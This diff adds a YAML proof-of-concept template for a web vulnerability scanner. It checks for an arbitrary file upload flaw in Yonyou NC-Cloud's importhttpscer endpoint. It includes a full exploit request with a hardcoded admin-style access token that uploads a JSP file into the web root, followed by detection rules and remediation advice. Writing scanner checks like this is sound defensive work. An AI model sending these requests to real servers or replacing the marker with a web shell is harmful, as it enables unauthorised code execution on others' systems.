@@ -1,0 +1,127 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0310
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /nccloud/mob/pfxx/manualload/importhttpscer
+    Headers: |-
+      accessToken: eyJhbGciOiJIUzUxMiJ9.eyJwa19ncm91cCI6IjAwMDE2QTEwMDAwMDAwMDAwSkI2IiwiZGF0YXNvdXJjZSI6IjEiLCJsYW5nQ29kZSI6InpoIiwidXNlclR5cGUiOiIxIiwidXNlcmlkIjoiMSIsInVzZXJDb2RlIjoiYWRtaW4ifQ.XBnY1J3bVuDMYIfPPJXb2QC0Pdv9oSvyyJ57AQnmj4jLMjxLDjGSIECv2ZjH9DW5T0JrDM6UHF932F5Je6AGxA
+      Content-Type: multipart/form-data; boundary=fd28cb44e829ed1c197ec3bc71748df0
+    PostData: |-
+      --fd28cb44e829ed1c197ec3bc71748df0
+      Content-Disposition: form-data; name="file"; filename="./webapps/nc_web/141172.jsp"
+
+      <%out.println(1111*1111);%>
+      --fd28cb44e829ed1c197ec3bc71748df0--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: ./webapps/nc_web/141172.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友NC-Cloud_importhttpscer接口存在任意文件上传漏洞
+    Description: |-
+      ```
+      POST /nccloud/mob/pfxx/manualload/importhttpscer HTTP/1.1
+      Host: 127.0.0.1
+      User-Agent: Mozilla/5.0 (Windows NT 5.1; rv:5.0) Gecko/20100101 Firefox/5.0 info
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Connection: close
+      accessToken: eyJhbGciOiJIUzUxMiJ9.eyJwa19ncm91cCI6IjAwMDE2QTEwMDAwMDAwMDAwSkI2IiwiZGF0YXNvdXJjZSI6IjEiLCJsYW5nQ29kZSI6InpoIiwidXNlclR5cGUiOiIxIiwidXNlcmlkIjoiMSIsInVzZXJDb2RlIjoiYWRtaW4ifQ.XBnY1J3bVuDMYIfPPJXb2QC0Pdv9oSvyyJ57AQnmj4jLMjxLDjGSIECv2ZjH9DW5T0JrDM6UHF932F5Je6AGxA
+      Content-Length: 190
+      Content-Type: multipart/form-data; boundary=fd28cb44e829ed1c197ec3bc71748df0
+
+      --fd28cb44e829ed1c197ec3bc71748df0
+      Content-Disposition: form-data; name="file"; filename="./webapps/nc_web/141172.jsp"
+
+      <%out.println(1111*1111);%>
+      --fd28cb44e829ed1c197ec3bc71748df0--
+      ```
+
+      上传后的路径 `http://127.0.0.1/141172.jsp`
+      上传请求里带的文件名是 `./webapps/nc_web/141172.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="用友-NC-Cloud"
+  en:
+    Name: Yonyou NC-Cloud importhttpscer Endpoint Arbitrary File Upload Vulnerability
+    Description: |-
+      ```
+      POST /nccloud/mob/pfxx/manualload/importhttpscer HTTP/1.1
+      Host: 127.0.0.1
+      User-Agent: Mozilla/5.0 (Windows NT 5.1; rv:5.0) Gecko/20100101 Firefox/5.0 info
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Connection: close
+      accessToken: eyJhbGciOiJIUzUxMiJ9.eyJwa19ncm91cCI6IjAwMDE2QTEwMDAwMDAwMDAwSkI2IiwiZGF0YXNvdXJjZSI6IjEiLCJsYW5nQ29kZSI6InpoIiwidXNlclR5cGUiOiIxIiwidXNlcmlkIjoiMSIsInVzZXJDb2RlIjoiYWRtaW4ifQ.XBnY1J3bVuDMYIfPPJXb2QC0Pdv9oSvyyJ57AQnmj4jLMjxLDjGSIECv2ZjH9DW5T0JrDM6UHF932F5Je6AGxA
+      Content-Length: 190
+      Content-Type: multipart/form-data; boundary=fd28cb44e829ed1c197ec3bc71748df0
+
+      --fd28cb44e829ed1c197ec3bc71748df0
+      Content-Disposition: form-data; name="file"; filename="./webapps/nc_web/141172.jsp"
+
+      <%out.println(1111*1111);%>
+      --fd28cb44e829ed1c197ec3bc71748df0--
+      ```
+
+      Uploaded path `http://127.0.0.1/141172.jsp`
+      The file name carried in the upload request is `./webapps/nc_web/141172.jsp`, **and** the request returns a success status with the file name echoed in the response body → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires a further visit to the uploaded path (a second step), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (a form echo page), this will produce a false positive, please review manually.
+    Solution: Upload endpoints must enforce authentication and perform dual validation of a whitelisted extension plus Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: app="用友-NC-Cloud"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
